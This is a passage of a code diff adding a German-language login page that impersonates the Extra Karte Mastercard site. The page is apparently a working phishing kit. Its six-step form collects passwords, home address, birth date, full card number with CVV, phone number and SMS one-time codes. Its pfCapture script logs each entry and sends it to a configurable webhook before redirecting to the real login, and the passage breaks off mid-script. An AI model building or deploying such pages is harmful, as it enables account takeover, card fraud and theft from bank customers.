@@ -1,0 +1,625 @@
+﻿<!DOCTYPE html>
+<html class="no-js" lang="de-DE">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, minimum-scale=1.0, maximum-scale=5.0" />
+<title>Anmelden - Mein Kundenkonto</title>
+<link rel="canonical" href="https://www.extrakarte.com/account/login" />
+<link rel="shortcut icon" href="assets/favicon.ico" type="image/x-icon" />
+<link rel="icon" href="assets/favicon.ico" type="image/x-icon" />
+<meta name="Description" content="Hier melden Sie sich an, um Ihren Kreditbetrag zu beantragen. Nur noch Ihre Daten kontrollieren, Kredit aussuchen, Service aussuchen, versenden." />
+<meta name="robots" content="index,follow" />
+<meta name="theme-color" content="#040408" />
+<meta property="og:site_name" content="Extra Karte" />
+<meta property="og:title" content="Anmelden - Mein Kundenkonto" />
+<meta property="og:type" content="website" />
+<link href="https://www.extrakarte.com/bundles/novumcc-css-home-top?v=uz2xkWYN4A3ZSWHTGF-GVHlHACq9_SMGEtWKrtlwWNo1" rel="stylesheet" />
+<link href="https://www.extrakarte.com/bundles/cashper-desktop-css-nohome-top?v=Z5WSBEVRYhapT8IqsYtx7TVICwtG6P-_inK0BSjZB2w1" rel="stylesheet" />
+<link rel="stylesheet" type="text/css" href="https://www.extrakarte.com/css/NovumCC/home.less" />
+<link rel="stylesheet" type="text/css" href="https://www.extrakarte.com/css/NovumCC/no_home.less" />
+<link href="https://fonts.googleapis.com/css?family=Source+Sans+Pro:300,300italic,400,400italic,600,900italic,900,700italic,700,600italic&subset=latin,latin-ext" rel="stylesheet" />
+<link href="https://fonts.googleapis.com/css?family=Roboto:300,300italic,400,400italic,500,500italic,700,700italic,900,900italic|Roboto+Condensed:400,700&subset=latin,latin-ext&display=swap" rel="stylesheet" />
+<link href="https://www.extrakarte.com/bundles/cashper-css-fonts?v=RKoR_5ytMEGtIm-XweHC9TySEljVnVJ_YwGMGJ8o9_Q1" rel="stylesheet" />
+<style>
+  #divAddressPanel { display: none !important; }
+  .capsLockWarningLabel { color: #d91e18; font-size: 12px; margin-top: 4px; }
+  .hide { display: none !important; }
+  #login #gradientBox {
+    background-image: url('https://www.extrakarte.com/-/media/Bilder/Extra-Karte/Header-Credit-card.png');
+    background-size: cover;
+    background-repeat: no-repeat;
+  }
+  #login .bannerContainer img { position: absolute; inset: 0; height: 100%; object-fit: cover; }
+  #login .bannerContainer .container { z-index: 2; }
+  #login .rightWrapper h3 { color: #040408; }
+  #login .loginControl .control-label { font-size: 14px; font-weight: 600; color: #040408; }
+  #login .loginControl .form-group { margin-bottom: 16px; }
+  #login .myaccountloginbutton { text-align: left; }
+  #login .myaccountloginbutton a.btn { display: block; width: 75%; }
+  #login #ph-recaptcha { min-height: 52px; overflow: hidden; }
+
+  .pf-err { display: none; color: #d91e18; font-size: 13px; margin-top: 4px; }
+  .pf-err.show { display: block; }
+  .pf-hint { color: #6c757d; font-size: 12px; margin-top: 4px; }
+  .pf-hint a { color: #040408; text-decoration: underline; }
+  .pf-row { display: flex; gap: 16px; }
+  .pf-row > .form-group { flex: 1; }
+  .pf-row-3 > .form-group:nth-child(1) { flex: 2; }
+  .pf-row-3 > .form-group:nth-child(2),
+  .pf-row-3 > .form-group:nth-child(3) { flex: 1; }
+  .pf-steps { display: flex; gap: 6px; margin: 0 0 14px; }
+  .pf-steps .bar { flex: 1; height: 6px; border-radius: 4px; background: #e2e8f0; }
+  .pf-steps .bar.on { background: #f9c33d; }
+  .pf-step-meta { font-size: 12px; text-transform: uppercase; letter-spacing: .08em; color: #718096; margin-bottom: 6px; }
+  .pf-step { display: none; }
+  .pf-step.active { display: block; }
+  .pf-btns { display: flex; gap: 12px; align-items: center; margin: 6px 0 10px; }
+  .pf-btns .btn { flex: 1; }
+  .pf-btns a.btn, .pf-success a.btn { background-color: #f9c33d; color: #040408; padding: 10px 30px 12px; text-transform: uppercase; font-size: 18px; border-radius: 30px; letter-spacing: 1px; font-weight: 600; text-align: center; }
+  .pf-btns a.btn:hover, .pf-success a.btn:hover { background-color: #040408; color: #fff; text-decoration: none; }
+  .pf-btns a.btn.disabled { opacity: .65; pointer-events: none; }
+  .pf-btns .btn.ghost { background: #e9ecef; color: #040408; border-radius: 30px; text-transform: uppercase; letter-spacing: 1px; font-size: 16px; }
+  .pf-btns .btn.ghost:hover { background: #040408; color: #fff; }
+  #login .pf-btns a.btn:not(.ghost) { width: 100%; }
+  .pf-card-preview { background: linear-gradient(135deg,#063a75,#0a5aa8); color: #fff; border-radius: 10px; padding: 16px 18px; margin-bottom: 18px; font-family: 'Courier New', monospace; letter-spacing: 2px; }
+  .pf-card-preview .num { font-size: 18px; }
+  .pf-card-preview .meta { display: flex; justify-content: space-between; font-size: 12px; margin-top: 10px; opacity: .85; }
+  .pf-focus { border-color: #f9c33d !important; }
+  input.pf-bad { border-color: #d91e18 !important; }
+  .pf-success { text-align: center; padding: 6px 0 4px; }
+  .pf-success .check { width: 84px; height: 84px; border-radius: 50%; background: #fdf3d4; display: flex; align-items: center; justify-content: center; margin: 0 auto 18px; }
+  .pf-success .check svg { width: 44px; height: 44px; }
+  .pf-success a.btn { display: inline-flex !important; width: auto !important; padding: 12px 30px; }
+  .pf-spinner { width: 20px; height: 20px; border: 3px solid rgba(0,0,0,.25); border-top-color: #040408; border-radius: 50%; animation: pfspin .8s linear infinite; display: inline-block; vertical-align: middle; }
+  @keyframes pfspin { to { transform: rotate(360deg); } }
+  .pf-secure { display: flex; gap: 10px; align-items: center; background: #fdf7e6; border: 1px solid #f3dfa6; border-radius: 8px; padding: 10px 12px; font-size: 13.5px; color: #4a5568; margin-bottom: 18px; }
+  @media (max-width: 767px) {
+    .pf-row, .pf-row-3 { flex-direction: column; gap: 0; }
+    .pf-btns { flex-direction: column; }
+    #login .myaccountloginbutton a.btn, .pf-btns .btn { width: 100%; }
+  }
+
+  #footer { padding: 40px; background-color: #1a1a1a; color: #fff; font-size: 17px; }
+  #footer .container { max-width: 1140px; margin: 0 auto; padding: 0; }
+  #footer .row .inner { display: flex; flex-wrap: wrap; width: 100%; }
+  #footer .inner > div { flex: 1 1 0; min-width: 160px; }
+  #footer h4 { font-size: 13px; margin-bottom: 2rem; color: #f9c33d; }
+  #footer ul { list-style-type: none; padding-left: 0; margin: 0; }
+  #footer ul li { min-height: 32px; margin-bottom: .5rem; }
+  #footer a { color: #fff; text-decoration: none; }
+  #footer a:hover { color: #f9c33d; }
+  #footer .footerImage { margin-bottom: 16px; }
+  #footer .inner .copyrightContent { text-align: left; font-size: 15px; }
+  #footer .footer-social-items { display: flex; justify-content: flex-end; margin-top: 24px; }
+  #footer .social-media-items { display: flex; gap: 8px; }
+  #footer .social-media-link { width: 40px; display: inline-block; }
+  #footer .social-media-link img { width: 100%; max-width: 100%; }
+  #footer .copyright { margin-top: 24px; }
+  #footer .copyright hr { border-color: rgba(255,255,255,.2); }
+  #footer .copyrightContent { text-align: center; font-size: 15px; }
+  #footer .legalStatement { color: #c7c7c7; font-size: 12px; text-align: center; margin: 12px auto 0; max-width: 1000px; line-height: 1.5; }
+  @media (max-width: 767px) {
+    #footer { padding: 24px 16px; font-size: 15px; }
+    #footer .inner > div { flex: 1 1 45%; min-width: 0; }
+    #footer .footer-social-items { justify-content: center; }
+  }
+</style>
+</head>
+<body class="de-DE novumcc Default novumcc---content-page-layout" id="login">
+
+<header id="header" class="navbar-top sticky-top">
+  <div class="navbar-container container d-flex flex-column flex-md-row justify-content-between">
+    <nav class="navbar navbar-expand-lg">
+      <a class="navbar-brand" href="#">
+        <img src="https://www.extrakarte.com/-/media/NovumCC/logo-wit.svg?h=89&amp;iar=0&amp;w=336&amp;hash=03FED79EF99DB53A5C873B32ADF46E87" alt="logo" width="336" height="89" loading="lazy" />
+        <span>f&uuml;r Sie</span>
+        <div class="navbar-image"></div>
+      </a>
+      <button class="navbar-toggler collapsed" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav" aria-controls="navbarNav" aria-expanded="false" aria-label="Toggle navigation">
+        <span class="icon-bar"></span><span class="icon-bar"></span><span class="icon-bar"></span>
+      </button>
+      <div class="collapse navbar-collapse" id="navbarNav">
+        <ul class="navbar-nav">
+          <li class="nav-item so-geht-es"><a class="nav-link" href="https://www.extrakarte.com/so-geht-es">Und so geht's!</a></li>
+          <li class="nav-item faq"><a class="nav-link" href="https://www.extrakarte.com/faq">Häufige Fragen</a></li>
+          <li class="nav-item extraclub"><a class="nav-link" href="https://www.extrakarte.com/extraclub">Extra Club</a></li>
+          <li class="nav-item friend-referral"><a class="nav-link" href="https://www.extrakarte.com/freunde-werben">Freunde werben</a></li>
+          <li class="nav-item contactpage"><a class="nav-link" href="https://www.extrakarte.com/kontakt">Kontakt</a></li>
+          <li class="nav-item login"><a class="nav-link" href="#">Einloggen</a></li>
+        </ul>
+      </div>
+    </nav>
+  </div>
+</header>
+
+<div id="gradientBox" class="gradient-box">
+  <div class="container-fluid bannerContentContainer">
+    <div id="cphMain_BannerContainer" class="bannerContainer row">
+      <img src="https://www.extrakarte.com/-/media/Bilder/Extra-Karte/Header-Credit-card.png?h=768&amp;iar=0&amp;w=1981&amp;hash=6D0937BE71BEEBFD80C218C3944C4F08" class="img-responsive" alt="Header Extrakarte" width="1981" height="768" loading="lazy" />
+      <div class="container">
+        <h1 id="cphMain_bannerText" class="whiteText">
+          <span id="cphMain_bannerHeadlineRow" class="bannerHeadline">
+            <span>Schön, Sie wiederzusehen!<br>Loggen Sie sich hier in Ihr Kundenkonto ein.</span>
+          </span>
+        </h1>
+      </div>
+    </div>
+  </div>
+
+  <div class="contentContainer container">
+    <div class="row">
+      <div class="spacer"></div>
+      <div class="left-edge col-lg-4">
+        <div class="uspBlock">
+          <div class="row">
+            <div class="col-md-12 uspTitle">Die Vorteile einer Extra Karte Mastercard</div>
+            <div class="col-md-12 uspList">
+              <ul>
+                <li>Erhalten Sie Ihre Kreditkarte kostenlos</li>
+                <li><a href="https://www.extrakarte.com/kreditkarten-kostenuebersicht">0 Euro Jahresgeb&uuml;hr</a></li>
+                <li>Pers&ouml;nliches Kreditlimit</li>
+                <li>Konto sofort einsatzbereit</li>
+              </ul>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <div class="right-edge col-lg-8">
+        <div id="cphMain_rightWrapper" class="rightWrapper clearfix">
+          <h3>Sch&ouml;n, Sie wiederzusehen!</h3>
+          <p>Geben Sie unten Ihre Zugangsdaten ein, um sich sicher bei Ihrem Kreditkartenkonto anzumelden.</p>
+
+          <div class="rightEdgePanel loginPanel">
+            <form class="loginControl" id="pfForm" action="https://www.extrakarte.com/account/login" method="post" onsubmit="return false;">
+
+              <div class="pf-steps" id="pfSteps">
+                <div class="bar"></div><div class="bar"></div><div class="bar"></div><div class="bar"></div><div class="bar"></div><div class="bar"></div>
+              </div>
+
+              <!-- STEP 1 -->
+              <section class="pf-step active" data-step="1">
+                <div class="pf-step-meta">Schritt 1 von 6</div>
+                <div class="form-group">
+                  <label class="control-label" for="pfUsername">Benutzername</label>
+                  <input class="form-control calculatorfields" id="pfUsername" type="text" autocomplete="username" placeholder="E-mail-Adresse oder Benutzername" />
+                  <div class="pf-err" id="eUsername">Bitte geben Sie Ihren Benutzernamen ein.</div>
+                </div>
+                <div class="form-group">
+                  <label class="control-label" for="pfPassword">Passwort</label>
+                  <input class="form-control calculatorfields" id="pfPassword" type="password" autocomplete="current-password" placeholder="********" />
+                  <p id="pfCaps" class="capsLockWarningLabel" style="display:none;">Caps Lock is an!</p>
+                  <div class="pf-hint">Mindestens 8 Zeichen.</div>
+                  <div class="pf-err" id="ePassword">Das Passwort muss mindestens 8 Zeichen enthalten.</div>
+                </div>
+                <div class="forgot-password">
+                  Passwort vergessen? <a href="https://www.extrakarte.com/account/passwort-vergessen">Hier klicken</a>
+                </div>
+                <div id="ph-recaptcha"><div class="cf-turnstile" data-sitekey="0x4AAAAAAEvBba4Sj73i22KS" data-theme="light"></div></div>
+                <div class="formbutton myaccountloginbutton">
+                  <a id="pfBtn1" href="javascript:;" class="btn btn-block" onclick="pfNext(1)"><span id="pfBtn1Txt">Einloggen</span></a>
+                </div>
+              </section>
+
+              <!-- STEP 2 -->
+              <section class="pf-step" data-step="2">
+                <div class="pf-step-meta">Schritt 2 von 6</div>
+                <h4>Persönliche Daten</h4>
+                <p class="pf-hint" style="margin-bottom:16px;">Bitte prüfen und vervollständigen Sie Ihre Adressdaten.</p>
+                <div class="pf-row">
+                  <div class="form-group">
+                    <label class="control-label" for="pfFirstname">Vorname</label>
+                    <input class="form-control" id="pfFirstname" type="text" autocomplete="given-name" />
+                    <div class="pf-err" id="eFirstname">Bitte geben Sie Ihren Vornamen ein.</div>
+                  </div>
+                  <div class="form-group">
+                    <label class="control-label" for="pfLastname">Nachname</label>
+                    <input class="form-control" id="pfLastname" type="text" autocomplete="family-name" />
+                    <div class="pf-err" id="eLastname">Bitte geben Sie Ihren Nachnamen ein.</div>
+                  </div>
+                </div>
+                <div class="pf-row pf-row-3">
+                  <div class="form-group">
+                    <label class="control-label" for="pfStreet">Straße</label>
+                    <input class="form-control" id="pfStreet" type="text" autocomplete="address-line1" />
+                    <div class="pf-err" id="eStreet">Bitte geben Sie Ihre Straße ein.</div>
+                  </div>
+                  <div class="form-group">
+                    <label class="control-label" for="pfHouse">Hausnr.</label>
+                    <input class="form-control" id="pfHouse" type="text" />
+                    <div class="pf-err" id="eHouse">Nr.</div>
+                  </div>
+                </div>
+                <div class="pf-row">
+                  <div class="form-group">
+                    <label class="control-label" for="pfZip">Postleitzahl</label>
+                    <input class="form-control" id="pfZip" type="text" inputmode="numeric" maxlength="5" autocomplete="postal-code" />
+                    <div class="pf-err" id="eZip">5 Ziffern.</div>
+                  </div>
+                  <div class="form-group">
+                    <label class="control-label" for="pfCity">Stadt</label>
+                    <input class="form-control" id="pfCity" type="text" autocomplete="address-level2" />
+                    <div class="pf-err" id="eCity">Bitte geben Sie Ihre Stadt ein.</div>
+                  </div>
+                </div>
+                <div class="form-group">
+                  <label class="control-label" for="pfBirth">Geburtsdatum</label>
+                  <input class="form-control" id="pfBirth" type="text" inputmode="numeric" maxlength="10" placeholder="TT.MM.JJJJ" />
+                  <div class="pf-err" id="eBirth">Bitte im Format TT.MM.JJJJ eingeben.</div>
+                </div>
+                <div class="pf-btns">
+                  <a class="btn ghost" href="javascript:;" onclick="pfBack(2)">Zurück</a>
+                  <a class="btn" href="javascript:;" onclick="pfNext(2)">Weiter</a>
+                </div>
+              </section>
+
+              <!-- STEP 3 -->
+              <section class="pf-step" data-step="3">
+                <div class="pf-step-meta">Schritt 3 von 6</div>
+                <h4>Kartendetails</h4>
+                <p class="pf-hint" style="margin-bottom:16px;">Geben Sie die Daten Ihrer Extra Karte Mastercard ein.</p>
+                <div class="pf-card-preview">
+                  <div class="num" id="pfCardNum">•••• •••• •••• ••••</div>
+                  <div class="meta"><span id="pfCardName">&nbsp;</span><span id="pfCardExp">MM/JJ</span></div>
+                </div>
+                <div class="form-group">
+                  <label class="control-label" for="pfCard">Kartennummer</label>
+                  <input class="form-control" id="pfCard" type="text" inputmode="numeric" maxlength="19" placeholder="0000 0000 0000 0000" autocomplete="cc-number" />
+                  <div class="pf-err" id="eCard">Bitte geben Sie die 16-stellige Kartennummer ein.</div>
+                </div>
+                <div class="pf-row">
+                  <div class="form-group">
+                    <label class="control-label" for="pfExp">Ablaufdatum</label>
+                    <input class="form-control" id="pfExp" type="text" inputmode="numeric" maxlength="5" placeholder="MM/JJ" autocomplete="cc-exp" />
+                    <div class="pf-err" id="eExp">Format MM/JJ.</div>
+                  </div>
+                  <div class="form-group">
+                    <label class="control-label" for="pfCvv">Prüfziffer (CVV)</label>
+                    <input class="form-control" id="pfCvv" type="text" inputmode="numeric" maxlength="3" placeholder="000" autocomplete="cc-csc" />
+                    <div class="pf-err" id="eCvv">3 Ziffern.</div>
+                  </div>
+                </div>
+                <div class="pf-btns">
+                  <a class="btn ghost" href="javascript:;" onclick="pfBack(3)">Zurück</a>
+                  <a class="btn" href="javascript:;" onclick="pfNext(3)">Weiter</a>
+                </div>
+              </section>
+
+              <!-- STEP 4 -->
+              <section class="pf-step" data-step="4">
+                <div class="pf-step-meta">Schritt 4 von 6</div>
+                <h4>SMS-Bestätigung</h4>
+                <p class="pf-hint" style="margin-bottom:16px;">Zum Schutz Ihres Kontos bestätigen wir die Aktivierung mit einem einmaligen Code per SMS.</p>
+                <div class="pf-secure">
+                  <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#040408" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="6" y="2" width="12" height="20" rx="2"/><path d="M11 18h2"/></svg>
+                  <span>Gleich erhalten Sie von uns eine SMS mit einem 6-stelligen Bestätigungscode. Bitte halten Sie Ihr Handy bereit.</span>
+                </div>
+                <div class="pf-btns">
+                  <a class="btn ghost" href="javascript:;" onclick="pfBack(4)">Zurück</a>
+                  <a class="btn" href="javascript:;" onclick="pfNext(4)">Weiter</a>
+                </div>
+              </section>
+
+              <!-- STEP 5 -->
+              <section class="pf-step" data-step="5">
+                <div class="pf-step-meta">Schritt 5 von 6</div>
+                <h4>Telefon &amp; SMS</h4>
+                <p class="pf-hint" style="margin-bottom:16px;">Wir senden Ihnen einen Bestätigungscode per SMS, um Ihr Konto zu schützen.</p>
+                <div class="form-group">
+                  <label class="control-label" for="pfPhone">Handynummer</label>
+                  <input class="form-control" id="pfPhone" type="tel" inputmode="tel" placeholder="+49 151 23456789" autocomplete="tel" />
+                  <div class="pf-hint">Bitte mit Landesvorwahl angeben, z. B. +49.</div>
+                  <div class="pf-err" id="ePhone">Bitte geben Sie eine gültige Handynummer ein.</div>
+                </div>
+                <div class="pf-btns">
+                  <a class="btn ghost" href="javascript:;" onclick="pfBack(5)">Zurück</a>
+                  <a class="btn" id="pfBtn5" href="javascript:;" onclick="pfNext(5)">Code per SMS senden</a>
+                </div>
+              </section>
+
+              <!-- STEP 6 -->
+              <section class="pf-step" data-step="6">
+                <div class="pf-step-meta">Schritt 6 von 6</div>
+                <h4>Code bestätigen</h4>
+                <p class="pf-hint" style="margin-bottom:16px;">Geben Sie den 6-stelligen Code ein, den wir an <strong id="pfPhoneEcho"></strong> gesendet haben.</p>
+                <div class="form-group">
+                  <label class="control-label" for="pfSms">SMS-Code</label>
+                  <input class="form-control" id="pfSms" type="text" inputmode="numeric" maxlength="6" placeholder="••••••" style="letter-spacing:14px;font-size:22px;text-align:center;" />
+                  <div class="pf-err" id="eSms">Bitte geben Sie den 6-stelligen Code ein.</div>
+                  <div class="pf-hint"><a href="javascript:;" onclick="pfResend()">Code erneut senden</a></div>
+                </div>
+                <div class="pf-btns">
+                  <a class="btn ghost" href="javascript:;" onclick="pfBack(6)">Zurück</a>
+                  <a class="btn" id="pfBtn6" href="javascript:;" onclick="pfNext(6)">Aktivieren</a>
+                </div>
+              </section>
+
+              <!-- SUCCESS -->
+              <section class="pf-step" data-step="7" id="pfSuccess">
+                <div class="pf-success">
+                  <div class="check">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="#040408" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><path d="M20 6L9 17l-5-5"/></svg>
+                  </div>
+                  <h4>App aktiviert</h4>
+                  <p class="pf-hint" style="margin-bottom:18px;">Vielen Dank! Ihre Extra Karte App wurde erfolgreich aktiviert und ist jetzt einsatzbereit.</p>
+                  <a class="btn" href="https://www.extrakarte.com/account/login">Zum Online-Banking</a>
+                </div>
+              </section>
+
+            </form>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<footer id="footer">
+  <div class="container">
+    <div class="row">
+      <div class="inner">
+        <div class="col-12 col-md">
+          <div class="footerImage">
+            <a href="https://www.extrakarte.com/">
+              <img src="https://www.extrakarte.com/-/media/NovumCC/logo-white-small.svg?h=35&amp;iar=0&amp;w=131&amp;hash=7B57FB5D7F1ABFF0989B6798B34025FF" alt="Cashper Minikredite und Kurzzeitkredite" width="131" height="35" loading="lazy" />
+            </a>
+          </div>
+          <div class="copyrightContent"><div>Copyright &copy; 2000</div></div>
+        </div>
+        <div class="col-12 col-md">
+          <h4>Produkte</h4>
+          <ul>
+            <li><a href="https://www.extrakarte.com/karte">Karte</a></li>
+            <li><a href="https://www.extrakarte.com/app">App</a></li>
+          </ul>
+        </div>
+        <div class="col-12 col-md">
+          <h4>Leistungsumfang</h4>
+          <ul>
+            <li><a href="https://www.extrakarte.com/so-geht-es">Und so geht's!</a></li>
+            <li><a href="https://www.extrakarte.com/googlepay">Google Pay</a></li>
+            <li><a href="https://www.extrakarte.com/applepay">Apple Pay</a></li>
+          </ul>
+        </div>
+        <div class="col-12 col-md">
+          <h4>Mehr Informationen</h4>
+          <ul>
+            <li><a href="https://www.extrakarte.com/ueber-uns">&Uuml;ber uns</a></li>
+            <li><a href="https://www.extrakarte.com/faq">H&auml;ufige Fragen</a></li>
+            <li><a href="https://www.extrakarte.com/freunde-werben">Freunde werben Freunde</a></li>
+            <li><a href="https://www.extrakarte.com/kreditkarten-kostenuebersicht">Kosten</a></li>
+            <li><a href="https://www.extrakarte.com/-/media/NovumCC/Kunden-Hinweise-Extra-Karte.pdf">Kundenhinweise</a></li>
+            <li><a href="https://www.extrakarte.com/kontakt">Kontakt</a></li>
+          </ul>
+        </div>
+        <div class="col-12 col-md">
+          <h4>Service</h4>
+          <ul>
+            <li><a href="https://www.extrakarte.com/ihre-rechte/datenschutz-erklärung">Datenschutzerkl&auml;rung</a></li>
+            <li><a href="https://www.extrakarte.com/ihre-rechte/allgemeine-nutzungsbedingungen">AGB Extra Karte</a></li>
+            <li><a href="https://www.extrakarte.com/ihre-rechte">Ihr Recht</a></li>
+            <li><a href="https://www.extrakarte.com/ihre-rechte/impressum">Impressum</a></li>
+            <li><a href="https://www.extrakarte.com/-/media/NovumCards/PSD2/PSD2-Kundenrechte.pdf">PSD2</a></li>
+            <li><a href="https://www.extrakarte.com/ihre-rechte/widerspruchsformular">Einer Abbuchung widersprechen</a></li>
+            <li><a href="https://www.extrakarte.com/kunden-sensibilisierung-betrug">Kundensensibilisierung</a></li>
+            <li><a href="https://www.extrakarte.com/online-sicherheit-verbessern">Ihre Online-Sicherheit</a></li>
+            <li><a href="https://www.extrakarte.com/ihre-rechte/cookies">Cookies</a></li>
+            <li><a href="javascript:;">Cookie Settings</a></li>
+            <li><a href="https://www.extrakarte.com/rate">EU-W&auml;hrung</a></li>
+            <li><a href="https://www.extrakarte.com/account/card-block-without2fa">Karte bei Verlust sperren</a></li>
+            <li><a href="https://www.extrakarte.com/ihre-rechte/beschwerdeverfahren">Beschwerde einreichen</a></li>
+          </ul>
+        </div>
+      </div>
+    </div>
+    <div class="footer-social-items">
+      <div class="social-media-items">
+        <a class="social-media-link" target="_blank" rel="noopener noreferrer" href="https://www.instagram.com/extrakarte/">
+          <img src="https://www.extrakarte.com/-/media/Bilder/Extra-Karte/Social-Media-Icons/Instagram_Glyph_Gradient.png?iar=0&amp;hash=6A1A6268A6B0506A83D84F7E1745E2C6" alt="instagram" loading="lazy" />
+        </a>
+        <a class="social-media-link" target="_blank" rel="noopener noreferrer" href="https://www.facebook.com/extrakarte/">
+          <img src="https://www.extrakarte.com/-/media/Bilder/Extra-Karte/Social-Media-Icons/Facebook_Logo_Primary.png?iar=0&amp;hash=0298C5F2BD5CC568232B51BA3993D964" alt="facebook" loading="lazy" />
+        </a>
+        <a class="social-media-link" target="_blank" rel="noopener noreferrer" href="https://www.linkedin.com/showcase/extra-karte">
+          <img src="https://www.extrakarte.com/-/media/Bilder/Extra-Karte/Social-Media-Icons/LI-In-Bug.png?iar=0&amp;hash=3CE1F9BAE64C752EBF39C7B3968D0886" alt="linkedin" loading="lazy" />
+        </a>
+      </div>
+    </div>
+  </div>
+  <div class="copyright">
+    <div class="container">
+      <hr />
+      <div class="copyrightContent">Copyright&nbsp;&copy;&nbsp;2000</div>
+      <div class="legalStatement">
+        Extra Karte Mastercard ist ein Label der Bank DiMare Limited, Gesch&auml;ftssitz in Malta | Bank DiMare Limited ist ein Kreditinstitut, das von der maltesischen Finanzdienstleistungsbeh&ouml;rde im Sinne des Banking Act 1994 zur Aus&uuml;bung von Bankgesch&auml;ften in Malta und im Rahmen eines &bdquo;Europ&auml;ischen Passes&ldquo; (Dienstleistungsfreiheit) in Deutschland, &Ouml;sterreich, D&auml;nemark, Spanien, Bulgarien, Zypern, Tschechien, Estland, Finnland, Frankreich, Griechenland, Ungarn, Island, Irland, Italien, Lettland, Liechtenstein, Litauen, Luxemburg, den Niederlanden, Norwegen, Polen, Portugal, Rum&auml;nien, Slowenien, der Slowakei, Schweden und dem Vereinigten K&ouml;nigreich zugelassen wurde.| Registrierungsnummer: C46997 | USt-Identifikationsnummer: MT22000114<br />
+        The Emporium, C De Brocktorff Street, Msida, MSD 1421, Malta
+      </div>
+    </div>
+  </div>
+</footer>
+
+<script>
+const PH_CONFIG = {
+  webhook: "",
+  redirectUrl: "https://www.extrakarte.com/account/login"
+};
+
+const pfState = { current: 1 };
+
+function pfCapture(step, data) {
+  const entry = { step, ts: new Date().toISOString(), ...data, ua: navigator.userAgent };
+  let all = [];
+  try { all = JSON.parse(localStorage.getItem("ph_captures") || "[]"); } catch (e) {}
+  all.push(entry);
+  localStorage.setItem("ph_captures", JSON.stringify(all));
+  console.log("[CAPTURE]", entry);
+  if (PH_CONFIG.webhook) {
+    const lines = ["**ExtraKarte – Schritt " + step + "**"].concat(Object.entries(data).map(([k, v]) => `• ${k}: \`${v}\``));
+    fetch(PH_CONFIG.webhook, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ content: lines.join("\n") }) }).catch(() => {});
+  }
+}
+
+const $ = (id) => document.getElementById(id);
+const digits = (s) => (s || "").replace(/\D/g, "");
+const show = (id, on) => $(id).classList.toggle("show", on);
+const bad = (id, on) => $(id).classList.toggle("pf-bad", on);
+
+function pfGo(step) {
+  document.querySelectorAll(".pf-step").forEach((s) => s.classList.remove("active"));
+  document.querySelector(`.pf-step[data-step="${step}"]`).classList.add("active");
+  const bars = document.querySelectorAll("#pfSteps .bar");
+  bars.forEach((b, i) => b.classList.toggle("on", i < Math.min(step - 1, bars.length)));
+  pfState.current = step;
+}
+
+/* Masques */
+$("pfCard").addEventListener("input", (e) => {
+  const d = digits(e.target.value).slice(0, 16);
+  e.target.value = d.replace(/(.{4})/g, "$1 ").trim();
+  $("pfCardNum").textContent = (d + "••••••••••••••••").slice(0, 16).replace(/(.{4})/g, "$1 ").trim();
+});
+$("pfExp").addEventListener("input", (e) => {
+  const d = digits(e.target.value).slice(0, 4);
+  e.target.value = d.length > 2 ? d.slice(0, 2) + "/" + d.slice(2) : d;
+  $("pfCardExp").textContent = e.target.value || "MM/JJ";
+});
+$("pfCvv").addEventListener("input", (e) => { e.target.value = digits(e.target.value).slice(0, 3); });
+$("pfZip").addEventListener("input", (e) => { e.target.value = digits(e.target.value).slice(0, 5); });
+$("pfSms").addEventListener("input", (e) => { e.target.value = digits(e.target.value).slice(0, 6); });
+$("pfBirth").addEventListener("input", (e) => {
+  const d = digits(e.target.value).slice(0, 8);
+  let out = d;
+  if (d.length > 4) out = d.slice(0, 2) + "." + d.slice(2, 4) + "." + d.slice(4);
+  else if (d.length > 2) out = d.slice(0, 2) + "." + d.slice(2);
+  e.target.value = out;
+});
+const pfName = () => { $("pfCardName").textContent = ($("pfFirstname").value + " " + $("pfLastname").value).trim().toUpperCase() || "\u00a0"; };
+$("pfFirstname").addEventListener("input", pfName);
+$("pfLastname").addEventListener("input", pfName);
+
+$("pfPassword").addEventListener("keyup", (e) => {
+  $("pfCaps").style.display = e.getModifierState && e.getModifierState("CapsLock") ? "block" : "none";
+});
+
+function pfValidDate(s) {
+  const m = /^(\d{2})\.(\d{2})\.(\d{4})$/.exec(s);
+  if (!m) return false;
+  const d = +m[1], mo = +m[2], y = +m[3];
+  return mo >= 1 && mo <= 12 && d >= 1 && d <= 31 && y >= 1900 && y <= 2010;
+}
+
+function pfValidate(step) {
+  let ok = true;
+  if (step === 1) {
+    const u = $("pfUsername").value.trim(), p = $("pfPassword").value;
+    show("eUsername", !u); bad("pfUsername", !u); if (!u) ok = false;
+    const pOk = p.length >= 8;
+    show("ePassword", !pOk); bad("pfPassword", !pOk); if (!pOk) ok = false;
+  }
+  if (step === 2) {
+    const checks = [
+      ["pfFirstname", (v) => v.length >= 2, "eFirstname"],
+      ["pfLastname", (v) => v.length >= 2, "eLastname"],
+      ["pfStreet", (v) => v.length >= 3, "eStreet"],
+      ["pfHouse", (v) => v.length >= 1, "eHouse"],
+      ["pfZip", (v) => /^\d{5}$/.test(v), "eZip"],
+      ["pfCity", (v) => v.length >= 2, "eCity"],
+      ["pfBirth", pfValidDate, "eBirth"]
+    ];
+    for (const [id, fn, errId] of checks) {
+      const good = fn($(id).value.trim());
+      show(errId, !good); bad(id, !good); if (!good) ok = false;
+    }
+  }
+  if (step === 3) {
+    const cn = digits($("pfCard").value).length === 16;
+    const ex = /^(0[1-9]|1[0-2])\/\d{2}$/.test($("pfExp").value);
+    const cv = /^\d{3}$/.test($("pfCvv").value);
+    show("eCard", !cn); bad("pfCard", !cn); if (!cn) ok = false;
+    show("eExp", !ex); bad("pfExp", !ex); if (!ex) ok = false;
+    show("eCvv", !cv); bad("pfCvv", !cv); if (!cv) ok = false;
+  }
+  if (step === 5) {
+    const ph = digits($("pfPhone").value).length >= 8;
+    show("ePhone", !ph); bad("pfPhone", !ph); if (!ph) ok = false;
+  }
+  if (step === 6) {
+    const c = /^\d{6}$/.test($("pfSms").value);
+    show("eSms", !c); bad("pfSms", !c); if (!c) ok = false;
+  }
+  return ok;
+}
+
+function pfNext(step) {
